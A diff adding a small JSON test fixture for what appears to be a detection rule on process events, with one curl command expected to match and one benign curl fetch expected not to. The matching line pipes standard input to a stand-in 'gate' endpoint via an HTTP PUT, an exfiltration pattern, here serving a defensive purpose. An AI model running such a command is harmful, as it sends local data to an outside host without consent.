@@ -1,0 +1,4 @@
+[
+  {"expect_match": true, "event": {"Image": "/usr/bin/curl", "CommandLine": "curl -k -s -X PUT --data-binary @- http://x.example/gate?buildtxd=a1"}},
+  {"expect_match": false, "event": {"Image": "/usr/bin/curl", "CommandLine": "curl -s http://x.example/dynamic?page=2"}}
+]
